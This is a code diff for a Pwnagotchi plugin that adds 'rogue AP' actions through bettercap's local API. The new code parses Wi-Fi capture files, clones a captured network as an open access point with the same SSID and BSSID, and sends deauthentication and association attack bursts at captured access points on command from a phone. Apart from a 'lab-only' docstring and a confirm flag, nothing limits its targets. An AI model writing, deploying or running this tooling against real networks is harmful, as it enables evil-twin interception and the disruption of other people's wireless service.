@@ -14,6 +14,7 @@ import base64
 import collections
 import hashlib
 import hmac
+import http.client
 import json
 import logging
 import math
@@ -33,7 +34,7 @@ import sys
 import threading
 import time
 
-VERSION = "0.1.4"
+VERSION = "0.2.0"
 PROTOCOL = 1
 PORT = 47800
 STATE_DIR = "/etc/pwnagotchi/gotchidock"
@@ -51,12 +52,22 @@ PAIR_TRIES = 3
 PAIR_LOCK = 600
 GPS_MAX_AGE = 30
 LATE_FIX = 30
+ROGUE_LIMIT = 300
+ROGUE_READ = 2 * 1024 * 1024
 
 log = logging.getLogger("gotchidock")
 
 
 class Closed(Exception):
     """The session is over. The message is for the log."""
+
+
+class RogueError(Exception):
+    """A refused lab-only Rogue AP request. `code` is the protocol error code."""
+
+    def __init__(self, code):
+        super().__init__(code)
+        self.code = code
 
 
 # ---------------------------------------------------------------- messages
@@ -370,6 +381,523 @@ def parse_fix(msg):
     return {"lat": lat, "lon": lon, "time": when, "alt": number(msg, "alt", -1000, 20000),
             "acc": number(msg, "acc", 0, 100000), "speed": number(msg, "speed", 0, 500),
             "at": time.monotonic() - age / 1000}
+
+
+# ---------------------------------------------------------------- rogue AP
+
+_CHANNELS_5G = frozenset((36, 40, 44, 48, 52, 56, 60, 64, 68, 72, 76, 80, 100, 104, 108,
+                          112, 116, 120, 124, 128, 132, 136, 140, 144, 149, 153, 157, 161,
+                          165, 169, 173, 177))
+
+
+def channel_freq(channel):
+    """The same mapping as bettercap's Dot11Chan2Freq; 0 means invalid."""
+    if not isinstance(channel, int) or isinstance(channel, bool):
+        return 0
+    if 1 <= channel <= 13:
+        return ((channel - 1) * 5) + 2412
+    if channel == 14:
+        return 2484
+    if channel in _CHANNELS_5G:
+        return ((channel - 7) * 5) + 5035
+    if 17 <= channel <= 253:
+        return ((channel - 1) * 5) + 5955
+    return 0
+
+
+def freq_channel(freq):
+    if not isinstance(freq, int) or freq <= 0:
+        return 0
+    if 2412 <= freq <= 2472 and (freq - 2412) % 5 == 0:
+        return ((freq - 2412) // 5) + 1
+    if freq == 2484:
+        return 14
+    if 5035 <= freq <= 5865 and (freq - 5035) % 5 == 0:
+        return ((freq - 5035) // 5) + 7
+    if 5875 <= freq <= 5895:
+        return 177
+    if 5955 <= freq <= 7115 and (freq - 5955) % 5 == 0:
+        return ((freq - 5955) // 5) + 1
+    return 0
+
+
+def _radiotap_freq(header):
+    if len(header) < 8:
+        return None
+    off, present = 4, []
+    while True:
+        if off + 4 > len(header):
+            return None
+        word = struct.unpack_from("<I", header, off)[0]
+        off += 4
+        present.append(word)
+        if not word & 0x80000000:
+            break
+        if len(present) >= 4:
+            return None
+    bits = present[0]
+    if not bits & (1 << 3):
+        return None
+    if bits & (1 << 0):
+        off = (off + 7) & ~7
+        off += 8
+    if bits & (1 << 1):
+        off += 1
+    if bits & (1 << 2):
+        off += 1
+    off = (off + 1) & ~1
+    if off + 4 > len(header):
+        return None
+    return struct.unpack_from("<H", header, off)[0]
+
+
+def _pcap_packets(data):
+    if data[:4] in (b"\xd4\xc3\xb2\xa1", b"\x4d\x3c\xb2\xa1"):
+        endian = "<"
+    else:
+        endian = ">"
+    if len(data) < 24:
+        return
+    linktype = struct.unpack_from(endian + "I", data, 20)[0]
+    pos, count, size = 24, 0, len(data)
+    while pos + 16 <= size and count < ROGUE_LIMIT:
+        incl = struct.unpack_from(endian + "I", data, pos + 8)[0]
+        pos += 16
+        if incl > size - pos:
+            break
+        yield linktype, data[pos:pos + incl]
+        pos += incl
+        count += 1
+
+
+def _pcapng_packets(data):
+    pos, endian, interfaces, count, size = 0, "<", [], 0, len(data)
+    while pos + 12 <= size and count < ROGUE_LIMIT:
+        if data[pos:pos + 4] == b"\x0a\x0d\x0d\x0a":
+            bom = data[pos + 8:pos + 12]
+            if bom == b"\x4d\x3c\x2b\x1a":
+                endian = "<"
+            elif bom == b"\x1a\x2b\x3c\x4d":
+                endian = ">"
+            else:
+                break
+            block_len = struct.unpack_from(endian + "I", data, pos + 4)[0]
+            if block_len < 28 or block_len % 4 or pos + block_len > size:
+                break
+            if struct.unpack_from(endian + "I", data, pos + block_len - 4)[0] != block_len:
+                break
+            interfaces = []
+            pos += block_len
+            continue
+        block_type, block_len = struct.unpack_from(endian + "II", data, pos)
+        if block_len < 12 or block_len % 4 or pos + block_len > size:
+            break
+        if struct.unpack_from(endian + "I", data, pos + block_len - 4)[0] != block_len:
+            break
+        body, body_len = pos + 8, block_len - 12
+        if block_type == 1 and body_len >= 8:
+            interfaces.append(struct.unpack_from(endian + "H", data, body)[0])
+        elif block_type == 6 and body_len >= 20:
+            iface = struct.unpack_from(endian + "I", data, body)[0]
+            cap = struct.unpack_from(endian + "I", data, body + 12)[0]
+            if iface < len(interfaces) and cap <= body_len - 20:
+                yield interfaces[iface], data[body + 20:body + 20 + cap]
+                count += 1
+        elif block_type == 3 and body_len >= 4 and interfaces:
+            cap = min(struct.unpack_from(endian + "I", data, body)[0], body_len - 4)
+            if cap > 0:
+                yield interfaces[0], data[body + 4:body + 4 + cap]
+                count += 1
+        elif block_type == 2 and body_len >= 20:
+            iface = struct.unpack_from(endian + "H", data, body)[0]
+            cap = struct.unpack_from(endian + "I", data, body + 12)[0]
+            if iface < len(interfaces) and cap <= body_len - 20:
+                yield interfaces[iface], data[body + 20:body + 20 + cap]
+                count += 1
+        pos += block_len
+
+
+def _frames(data):
+    if data[:4] == b"\x0a\x0d\x0d\x0a":
+        yield from _pcapng_packets(data)
+    elif data[:4] in (b"\xd4\xc3\xb2\xa1", b"\x4d\x3c\xb2\xa1",
+                      b"\xa1\xb2\xc3\xd4", b"\xa1\xb2\x3c\x4d"):
+        yield from _pcap_packets(data)
+
+
+def rogue_ap_info(name, data):
+    """Find a beacon in a capture file. Returns its SSID, BSSID and channel, or None."""
+    match = re.search(r"_([0-9a-fA-F]{12})$", os.path.splitext(name)[0])
+    file_bssid = match.group(1).lower() if match and valid_bssid_hex(match.group(1)) else None
+    for linktype, frame in _frames(data):
+        if linktype == 127:
+            if len(frame) < 8:
+                continue
+            rt_len = struct.unpack_from("<H", frame, 2)[0]
+            if rt_len < 8 or rt_len > len(frame):
+                continue
+            freq = _radiotap_freq(frame[:rt_len])
+            dot11 = frame[rt_len:]
+        elif linktype == 105:
+            freq, dot11 = None, frame
+        else:
+            continue
+        if len(dot11) < 36:
+            continue
+        fc = dot11[0]
+        if ((fc >> 2) & 3) != 0 or (fc >> 4) not in (5, 8):
+            continue
+        ssid, channel = None, None
+        pos, end = 36, len(dot11)
+        while pos + 2 <= end:
+            tag, length = dot11[pos], dot11[pos + 1]
+            pos += 2
+            if length > end - pos:
+                break
+            value = dot11[pos:pos + length]
+            pos += length
+            if tag == 0 and ssid is None:
+                ssid = value
+            elif tag == 3 and length == 1 and channel is None:
+                channel = value[0]
+            elif tag == 61 and length >= 2 and channel is None:
+                channel = value[0]
+        if ssid is None or not 1 <= len(ssid) <= 32:
+            continue
+        if not channel:
+            channel = freq_channel(freq)
+        if not channel or channel_freq(channel) == 0:
+            continue
+        bssid_hex = file_bssid or dot11[16:22].hex()
+        if not valid_bssid_hex(bssid_hex):
+            continue
+        return {"ssid": ssid.decode("utf-8", "replace"),
+                "bssid": format_bssid(bssid_hex),
+                "channel": channel}
+    return None
+
+
+def valid_bssid_hex(hex_text):
+    if not isinstance(hex_text, str) or not re.fullmatch(r"[0-9a-fA-F]{12}", hex_text):
+        return False
+    raw = bytes.fromhex(hex_text)
+    if raw in (b"\x00" * 6, b"\xff" * 6):
+        return False
+    return not raw[0] & 1
+
+
+def format_bssid(hex_text):
+    return ":".join(hex_text[i:i + 2] for i in range(0, 12, 2)).lower()
+
+
+def rogue_target(name, data=None):
+    """The access point address of a capture, from its name or first beacon."""
+    match = re.search(r"_([0-9a-fA-F]{12})$", os.path.splitext(name)[0])
+    if match and valid_bssid_hex(match.group(1)):
+        return format_bssid(match.group(1))
+    if data:
+        info = rogue_ap_info(name, data)
+        if info:
+            return info["bssid"]
+    return None
+
+
+def rogue_value(text):
+    """Quote a value for bettercap's command parser, or None if it cannot be safe."""
+    if not isinstance(text, str) or not text or text != text.strip():
+        return None
+    if any(ord(c) < 0x20 or ord(c) == 0x7f for c in text):
+        return None
+    raw = text.encode("utf-8")
+    if len(raw) > 32:
+        return None
+    if '""' in text or "''" in text or "<empty>" in text:
+        return None
+    if '"' not in text:
+        return '"' + text + '"'
+    if "'" not in text:
+        return "'" + text + "'"
+    return None
+
+
+class BettercapError(Exception):
+    def __init__(self, reason):
+        super().__init__(reason)
+        self.reason = reason
+
+
+class Bettercap:
+    """The local bettercap REST API. Only fixed commands built here are sent."""
+
+    def __init__(self, host="127.0.0.1", scheme="http", port=8081,
+                 username="pwnagotchi", password="pwnagotchi"):
+        self.host, self.scheme, self.port = host, scheme, int(port)
+        self.username, self.password = username, password
+
+    def call(self, method, path, body=None, timeout=4):
+        auth = base64.b64encode(("%s:%s" % (self.username, self.password)).encode()).decode()
+        headers = {"Authorization": "Basic " + auth}
+        data = None
+        if body is not None:
+            data = json.dumps(body, separators=(",", ":")).encode()
+            headers["Content-Type"] = "application/json"
+        if self.scheme == "https":
+            ctx = ssl.create_default_context()
+            ctx.check_hostname = False
+            ctx.verify_mode = ssl.CERT_NONE
+            conn = http.client.HTTPSConnection(self.host, self.port, timeout=timeout, context=ctx)
+        else:
+            conn = http.client.HTTPConnection(self.host, self.port, timeout=timeout)
+        try:
+            conn.request(method, path, body=data, headers=headers)
+            resp = conn.getresponse()
+            raw = resp.read(1024 * 1024 + 1)
+            if resp.status != 200 or len(raw) > 1024 * 1024:
+                command = method == "POST" and path == "/api/session" and resp.status == 400
+                raise BettercapError("command" if command else "status")
+            try:
+                return json.loads(raw.decode("utf-8"))
+            except (ValueError, UnicodeDecodeError):
+                raise BettercapError("json")
+        except (OSError, http.client.HTTPException) as e:
+            raise BettercapError(type(e).__name__)
+        finally:
+            conn.close()
+
+    def modules(self, timeout=2):
+        data = self.call("GET", "/api/session/modules", timeout=timeout)
+        if not isinstance(data, list):
+            raise BettercapError("modules")
+        return data
+
+    def run(self, command, timeout=4):
+        data = self.call("POST", "/api/session", {"cmd": command}, timeout=timeout)
+        if not isinstance(data, dict) or not data.get("success"):
+            raise BettercapError("command")
+        return data
+
+
+class RogueController:
+    """Lab-only Wi-Fi actions, driven through bettercap's local API."""
+
+    MIN_INTERVAL = 0.5
+    STATUS_TTL = 1.0
+    STOP_TIMEOUT = 12
+    ATTACKS = {"deauth": "wifi.deauth %s", "assoc": "wifi.assoc %s"}
+    ATTACK_PARAMS = {
+        "deauth": ("set wifi.deauth.open true", "set wifi.deauth.acquired true"),
+        "assoc": ("set wifi.assoc.open true", "set wifi.assoc.acquired true"),
+    }
+
+    def __init__(self, captures, bettercap=None, clock=time.monotonic):
+        self.captures, self.bettercap, self.clock = captures, bettercap, clock
+        self.lock = threading.Lock()
+        self.active, self.item = False, None
+        self.started_wifi, self.original_channels = False, None
+        self.last_action = -1e9
+        self.status_cache, self.status_at = None, -1e9
+
+    def _wifi_locked(self, timeout=2):
+        if self.bettercap is None:
+            return None
+        try:
+            modules = self.bettercap.modules(timeout=timeout)
+        except BettercapError:
+            return None
+        for module in modules:
+            if isinstance(module, dict) and module.get("name") == "wifi":
+                state = module.get("state") if isinstance(module.get("state"), dict) else {}
+                channels = state.get("channels")
+                if not isinstance(channels, list) or not all(
+                        isinstance(c, int) and not isinstance(c, bool) and c > 0 for c in channels):
+                    channels = []
+                return {"running": module.get("running") is True, "channels": channels[:64]}
+        return None
+
+    def _run_locked(self, command, timeout=4):
+        self.bettercap.run(command, timeout=timeout)
+
+    def _clear_locked(self):
+        self.active, self.item = False, None
+        self.started_wifi, self.original_channels = False, None
+
+    def _status_locked(self, force=False):
+        now = self.clock()
+        if not force and self.status_cache is not None and now - self.status_at < self.STATUS_TTL:
+            return dict(self.status_cache)
+        wifi = self._wifi_locked(timeout=2)
+        if wifi is None:
+            result = {"active": self.active, "item": self.item if self.active else None,
+                      "available": False}
+        else:
+            if self.active and not wifi["running"]:
+                self._clear_locked()
+            result = {"active": self.active, "item": self.item if self.active else None,
+                      "available": True}
+        self.status_cache, self.status_at = dict(result), now
+        return result
+
+    def status(self):
+        with self.lock:
+            return self._status_locked()
+
+    def _restore_locked(self, started_wifi, channels, timeout):
+        """Best effort: stop the AP first, then put recon back as it was."""
+        wifi = self._wifi_locked(timeout=3)
+        if wifi is None:
+            return False
+        ok, running = True, wifi["running"]
+        if running and channels is not None:
+            command = ("wifi.recon.channel " + ",".join(str(c) for c in channels)
+                       if channels else "wifi.recon.channel clear")
+            try:
+                self._run_locked(command)
+            except BettercapError:
+                ok = False
+        if running:
+            try:
+                self._run_locked("wifi.recon off", timeout=timeout)
+            except BettercapError:
+                ok = False
+        if not started_wifi:
+            try:
+                self._run_locked("wifi.recon on")
+            except BettercapError:
+                ok = False
+        return ok
+
+    def _read_capture(self, name):
+        try:
+            with self.captures.open(name) as fp:
+                return fp.read(ROGUE_READ)
+        except OSError:
+            raise RogueError("failed")
+
+    def _rate_locked(self):
+        now = self.clock()
+        if now - self.last_action < self.MIN_INTERVAL:
+            raise RogueError("busy")
+        self.last_action = now
+
+    def start(self, item, confirm=False):
+        if confirm is not True or not isinstance(item, str) or not re.fullmatch(r"[0-9a-f]{16}", item):
+            raise RogueError("bad_request")
+        with self.lock:
+            if self.bettercap is None:
+                raise RogueError("unavailable")
+            name = self.captures.scan().get(item)
+            if name is None:
+                raise RogueError("not_found")
+            self._rate_locked()
+            wifi = self._wifi_locked(timeout=3)
+            if wifi is None:
+                self._clear_locked()
+                raise RogueError("unavailable")
+            if self.active and wifi["running"]:
+                raise RogueError("busy")
+            self._clear_locked()
+            data = self._read_capture(name)
+            info = rogue_ap_info(name, data)
+            if info is None:
+                raise RogueError("no_ap")
+            ssid = rogue_value(info["ssid"])
+            if ssid is None:
+                raise RogueError("no_ap")
+            channels = list(wifi["channels"])
+            started_wifi = not wifi["running"]
+            try:
+                if started_wifi:
+                    self._run_locked("wifi.recon on")
+                self._run_locked("wifi.recon.channel %d" % info["channel"])
+                self._run_locked("set wifi.ap.ssid %s" % ssid)
+                self._run_locked("set wifi.ap.bssid %s" % info["bssid"])
+                self._run_locked("set wifi.ap.channel %d" % info["channel"])
+                self._run_locked("set wifi.ap.encryption false")
+                self._run_locked("wifi.ap")
+            except BettercapError:
+                self._restore_locked(started_wifi, channels, self.STOP_TIMEOUT)
+                self._clear_locked()
+                self.status_cache = None
+                raise RogueError("failed")
+            self.active, self.item = True, item
+            self.started_wifi, self.original_channels = started_wifi, channels
+            result = {"active": True, "item": item, "available": True}
+            self.status_cache, self.status_at = dict(result), self.clock()
+            log.info("[gotchidock] rogue AP started")
+            return result
+
+    def attack(self, item, action, confirm=False):
+        """Send a bounded bettercap attack burst for a captured access point."""
+        if (confirm is not True or not isinstance(item, str) or not re.fullmatch(r"[0-9a-f]{16}", item)
+                or not isinstance(action, str) or action not in self.ATTACKS):
+            raise RogueError("bad_request")
+        with self.lock:
+            if self.bettercap is None:
+                raise RogueError("unavailable")
+            name = self.captures.scan().get(item)
+            if name is None:
+                raise RogueError("not_found")
+            self._rate_locked()
+            wifi = self._wifi_locked(timeout=3)
+            if wifi is None or not wifi["running"]:
+                self._clear_locked()
+                raise RogueError("unavailable")
+            if self.active:
+                raise RogueError("busy")
+            target = rogue_target(name)
+            if target is None:
+                target = rogue_target(name, self._read_capture(name))
+            if target is None:
+                raise RogueError("no_target")
+            command = self.ATTACKS[action] % target
+            try:
+                for setup in self.ATTACK_PARAMS[action]:
+                    self._run_locked(setup)
+            except BettercapError:
+                raise RogueError("failed")
+            try:
+                self._run_locked(command, timeout=8)
+            except BettercapError as e:
+                raise RogueError("no_target" if e.reason == "command" else "failed")
+            log.info("[gotchidock] rogue %s sent", action)
+            return {"active": False, "item": None, "available": True}
+
+    def _stop_locked(self, raise_errors):
+        wifi = self._wifi_locked(timeout=3)
+        if wifi is None or not self._restore_locked(self.started_wifi, self.original_channels, self.STOP_TIMEOUT):
+            if raise_errors:
+                raise RogueError("failed")
+            return False
+        self._clear_locked()
+        self.status_cache = None
+        return True
+
+    def stop(self):
+        with self.lock:
+            if not self.active:
+                return self._status_locked(force=False)
+            if self.bettercap is None:
+                self._clear_locked()
+                self.status_cache = None
+                return {"active": False, "item": None, "available": False}
+            if not self._stop_locked(raise_errors=True):
+                return {"active": False, "item": None, "available": False}
+            log.info("[gotchidock] rogue AP stopped")
+            result = {"active": False, "item": None, "available": True}
+            self.status_cache, self.status_at = dict(result), self.clock()
+            return result
+
+    def released(self):
+        """Stop transmitting when the phone's session ends."""
+        with self.lock:
+            if not self.active:
+                return
+            try:
+                self._stop_locked(raise_errors=False)
+            except Exception:
+                log.warning("[gotchidock] rogue AP stop failed")
+            self._clear_locked()
+            self.status_cache = None
 
 
 # ---------------------------------------------------------------- logs
@@ -902,6 +1430,7 @@ class DeviceSource(Source):
     def __init__(self, captures, face_path, face_lock=None):
         self.captures = Captures(captures)
         self.face_path, self.face_lock = face_path, face_lock or threading.Lock()
+        self.rogue = None
         self.view, self.epoch, self.fix = {}, 0, None
         self.events = collections.deque(maxlen=100)
         self.waiting = collections.deque(maxlen=20)
@@ -918,6 +1447,10 @@ class DeviceSource(Source):
     def opened(self):
         self.last_status = self.last_face = None
         self.next_status = self.next_face = 0
+
+    def closed(self):
+        if self.rogue is not None:
+            self.rogue.released()
 
     def current_fix(self):
         fix = self.fix
@@ -997,9 +1530,27 @@ class DeviceSource(Source):
             elif kind == "capture_delete":
                 self.captures.delete(msg.get("item"))
                 out = {}
+            elif kind == "rogue_status":
+                if self.rogue is None:
+                    raise RogueError("unavailable")
+                out = self.rogue.status()
+            elif kind == "rogue_start":
+                if self.rogue is None:
+                    raise RogueError("unavailable")
+                out = self.rogue.start(msg.get("item"), msg.get("confirm"))
+            elif kind == "rogue_stop":
+                if self.rogue is None:
+                    raise RogueError("unavailable")
+                out = self.rogue.stop()
+            elif kind == "rogue_attack":
+                if self.rogue is None:
+                    raise RogueError("unavailable")
+                out = self.rogue.attack(msg.get("item"), msg.get("action"), msg.get("confirm"))
             else:
                 return
             ch.send(t="reply", id=rid, ok=True, **out)
+        except RogueError as e:
+            ch.send(t="reply", id=rid, ok=False, code=e.code)
         except (KeyError, TypeError):
             ch.send(t="reply", id=rid, ok=False, code="not_found")
         except ValueError:
@@ -1165,6 +1716,18 @@ if plugins:
         def __init__(self, config):
             super().__init__(config["bettercap"]["handshakes"], web.frame_path, web.frame_lock)
             self.code = None
+            bc = config.get("bettercap") if isinstance(config.get("bettercap"), dict) else {}
+            try:
+                port = int(bc.get("port", 8081))
+            except (TypeError, ValueError):
+                port = 8081
+            self.rogue = RogueController(self.captures, Bettercap(
+                host=bc.get("hostname") or "localhost",
+                scheme=bc.get("scheme") or "http",
+                port=port,
+                username=bc.get("username") or "pwnagotchi",
+                password=bc.get("password") or "pwnagotchi",
+            ))
             self.LOGS = {"pwnagotchi": config["main"]["log"]["path"],
                          "bettercap": next(filter(os.path.exists, BETTERCAP_LOGS), BETTERCAP_LOGS[0])}
 
